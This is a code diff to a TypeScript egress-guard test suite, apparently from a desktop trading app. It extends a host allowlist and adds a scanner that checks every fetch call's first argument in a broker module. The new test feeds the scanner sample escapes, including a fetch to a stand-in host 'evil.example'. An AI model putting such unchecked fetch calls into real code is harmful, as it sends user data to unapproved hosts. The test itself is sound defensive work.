@@ -35,6 +35,8 @@ const root = process.cwd();
 /** Literal destination hosts that may appear at an egress call site or in the
  *  Tauri layer. host → why it is allowed. */
 const ALLOWED_HOSTS: Record<string, string> = {
+  "tauri.localhost":
+    "NOT network egress — the Tauri 2 webview's own local origin on Windows (src-tauri/src/lib.rs:358-361 `local_page`, v4.9.0 W1 B-START): the shell navigates to its bundled loading/ pages, which Tauri serves in-process; no DNS lookup or socket leaves the machine.",
   "api.dhan.co":
     "Dhan v2 tradebook pull (lib/import/api/dhan.ts) — user-triggered broker import, sends only the user's own token.",
   "auth.dhan.co":
@@ -126,6 +128,37 @@ const HTTP_CLIENT_PACKAGES = /^(?:axios|node-fetch|undici|got|ky|superagent|requ
 // comma or star; those three are exactly the MIME-wildcard shapes.
 function stripComments(src: string): string {
   return src.replace(/(?<![\w,*])\/\*[\s\S]*?\*\//g, "").replace(/(^|[^:])\/\/.*$/gm, "$1");
+}
+
+/** Every `fetch(` call's FIRST argument, as written (up to its top-level `,` or `)`), so a
+ *  property access, a call, a concatenation or a template is seen — not just a bare name. */
+function kotakFetchFirstArgs(src: string): string[] {
+  const out: string[] = [];
+  for (const m of src.matchAll(/\bfetch\(/g)) {
+    let depth = 0;
+    let i = m.index! + m[0].length;
+    const start = i;
+    let inTpl = false;
+    for (; i < src.length; i++) {
+      const c = src[i];
+      if (c === "`") inTpl = !inTpl;
+      else if (inTpl) continue;
+      else if (c === "(" || c === "[" || c === "{") depth++;
+      else if (c === ")" || c === "]" || c === "}") {
+        if (depth === 0) break;
+        depth--;
+      } else if (c === "," && depth === 0) break;
+    }
+    out.push(src.slice(start, i).trim());
+  }
+  return out;
+}
+
+/** The two first arguments a Kotak fetch may carry: `url` (built through `baseOf`, pinned
+ *  separately) or a template on the KOTAK_LOGIN_BASE literal with no other interpolation. */
+function kotakFetchArgAllowed(arg: string): boolean {
+  if (arg === "url") return true;
+  return /^`\$\{KOTAK_LOGIN_BASE\}\/[A-Za-z0-9/_-]*`$/.test(arg);
 }
 
 /** Host of an absolute URL string, or null if it is not absolute. Returns
@@ -309,10 +342,34 @@ describe("egress guard — the zero-telemetry claim is enforced, not asserted", 
     expect(src).toMatch(/export function assertKotakBaseUrl\(/);
     expect(src).toMatch(/host === "kotaksecurities\.com" \|\| host\.endsWith\("\.kotaksecurities\.com"\)/);
     expect(src).toMatch(/function baseOf\([^)]*\)[^{]*\{\s*const url = assertKotakBaseUrl\(/);
-    const variableFetches = [...src.matchAll(/\bfetch\(\s*([A-Za-z_]\w*)\s*,/g)].map((m) => m[1]);
-    expect(variableFetches).toEqual(["url"]);
+    // v4.9.0 W1 IN-08 T-A2: EVERY fetch's first argument is classified, not just a bare identifier —
+    // the old `/\bfetch\(\s*([A-Za-z_]\w*)\s*,/` never saw `fetch(session.baseUrl, …)` or a template
+    // built on anything but the login literal. Only `url` (derived through baseOf) and a template on
+    // KOTAK_LOGIN_BASE may reach the network.
+    const firstArgs = kotakFetchFirstArgs(src);
+    expect(firstArgs.filter((a) => !kotakFetchArgAllowed(a))).toEqual([]);
+    expect(firstArgs.filter((a) => a === "url")).toEqual(["url"]);
     expect(src).toMatch(/const url = `\$\{baseOf\(session\.baseUrl\)\}\/quick\/user\/trades`;/);
     expect(src).toMatch(/baseUrl: baseOf\(raw\)/);
+  });
+
+  it("the Kotak fetch-argument scan sees a property or template argument the old regex missed (IN-08 T-A2)", () => {
+    const oldScan = (s: string) => [...s.matchAll(/\bfetch\(\s*([A-Za-z_]\w*)\s*,/g)].map((m) => m[1]);
+    const escapes = [
+      "await fetch(session.baseUrl, { method: 'GET' });",
+      "await fetch(`${session.baseUrl}/quick/user/trades`, { headers });",
+      "await fetch(`https://evil.example/x`, {});",
+      "await fetch(baseOf(raw) + '/x', {});",
+      "await fetch(session.baseUrl);",
+    ];
+    for (const e of escapes) {
+      expect(oldScan(e), e).toEqual([]); // the old pin could not see it
+      const args = kotakFetchFirstArgs(e);
+      expect(args, e).toHaveLength(1);
+      expect(kotakFetchArgAllowed(args[0]!), e).toBe(false); // the new one refuses it
+    }
+    expect(kotakFetchFirstArgs("await fetch(url, {});").map(kotakFetchArgAllowed)).toEqual([true]);
+    expect(kotakFetchFirstArgs("await fetch(`${KOTAK_LOGIN_BASE}/tradeApiLogin`, {});").map(kotakFetchArgAllowed)).toEqual([true]);
   });
 
   it("exactly ONE source file names api.telegram.org — every Telegram path goes through lib/telegram/send.ts (v4.7.0 C5)", () => {
